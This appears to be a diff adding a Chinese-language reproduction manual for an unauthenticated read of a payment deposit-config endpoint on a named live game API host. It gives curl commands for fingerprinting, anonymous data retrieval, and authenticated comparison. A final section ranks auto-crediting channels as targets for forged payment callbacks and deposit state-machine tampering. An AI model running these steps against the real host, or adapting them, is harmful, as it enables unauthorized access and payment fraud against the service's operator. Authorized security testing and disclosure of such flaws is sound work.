@@ -1,0 +1,62 @@
+# tg-game-api /api/payment/deposit-config 未授权读取充值通道配置（复现手册）
+
+## 前置条件
+- 目标 https://api.kyyl.top 443 可达（端点在 **api 子域**，打主站 SPA 域名无效）。
+- 零凭据：无需任何账号、Cookie 或 Authorization 头。
+- 命令必须 `--noproxy '*'` 直连（走本地代理会得 000/TLS EOF 假阴性）。
+- 串行请求、间隔 ≥2s，避免触发限速污染判读。
+
+## 复现步骤
+
+### ① 后端指纹确认（排除 CDN/SPA 假响应）
+```bash
+curl -sk --noproxy '*' https://api.kyyl.top/health
+```
+判据：HTTP 200，body 为 `{"ok":true,"service":"tg-game-api"}`（35B）——证明打的是同后端 Express 网关，不是 CDN/前端静态页兜底。
+
+### ② 主判据：匿名未授权读取
+```bash
+curl -sk --noproxy '*' -w '\n[%{http_code} %{size_download}B]\n' \
+  https://api.kyyl.top/api/payment/deposit-config
+```
+判据：HTTP 200、4165 字节，body 结构：
+```json
+{"success":true,"data":{"methods":[...],"channels":{
+  "usdt":[{"id":1,"channelName":"TRON / TRcontrol channel0",
+           "address":"<TRON_DEPOSIT_ADDRESS>","minAmount":"10.00",
+           "maxAmount":"500000.00","manualReview":true}],
+  "okpay":[{"id":2,"accountNo":"<OKPAY_ACCOUNT>","autoEnabled":true}],
+  "kkpay":[{"id":4,"manualReview":false}],
+  "dali":[{"id":5,"manualReview":false}],
+  "aba":[{"id":6,"manualReview":false}]},
+ "depositEnabled":true,
+ "onchain":{"depositUsdtMode":"dedicated_auto","confirmCount":3}}}
+```
+命中特征：含 `channels.usdt[].address`（链上收款地址）、`okpay[].accountNo`、每条通道的 id/限额/`autoEnabled`/`manualReview` 布尔、顶层 `depositEnabled` 与 `onchain.depositUsdtMode/confirmCount`。
+
+### ③ 阴性对照：确认同后端鉴权中间件是活的（排除"全站无鉴权"解释）
+```bash
+curl -sk --noproxy '*' https://api.kyyl.top/api/me                 # → 401
+curl -sk --noproxy '*' -X POST https://api.kyyl.top/api/deposits/okpay/create  # → 401
+```
+判据：均返回 401 `{"success":false,"error":{"code":"UNAUTHORIZED","message":"Missing session"}}`。此时 deposit-config 的 200 才可定性为"单独漏挂鉴权的例外"。
+
+### ④ 对照确认：带合法会话响应与匿名逐字节一致（排除"匿名被降级返回精简字段"解释）
+```bash
+curl -sk --noproxy '*' -H "Authorization: Bearer <USER_JWT>" \
+  -w '\n[%{http_code} %{size_download}B]\n' \
+  https://api.kyyl.top/api/payment/deposit-config -o logged_in.json
+diff <(匿名响应落盘) logged_in.json
+```
+判据：同样 200/4165B 且与匿名响应逐字节一致 → 接口确实未做任何身份校验。
+
+## 利用价值（通道选型情报）
+泄露物 = 真实可收款地址（USDT TRON 通道 + Okpay 账号）+ 五条通道的 id/限额/入账模式标记。无需注册即可完整枚举入金面：
+- `manualReview:false`（kkpay/dali/aba）或 `autoEnabled:true`（okpay）的通道优先作为支付回调伪造 / 状态机篡改的选型目标（自动入账意味着无需人工复核即可落账）。
+- `onchain.depositUsdtMode:"dedicated_auto" + confirmCount:3` 提示链上入金自动确认机制，为"少量真实转账触发自动入账"类验证提供参数依据。
+
+## 失败时常见原因
+- 响应 404/SPA HTML：打错了域名——端点在 api 子域，不在主站 SPA 域。
+- 000/TLS EOF：走了本地代理，补 `--noproxy '*'`。
+- 返回 401：目标已修复该接口鉴权，或域名已换后端——停止重试，不要硬打。
+- 字段精简/无收款地址：先跑 ④ 对照，确认是否为降级实现；逐字节一致才可下"未挂鉴权"结论。
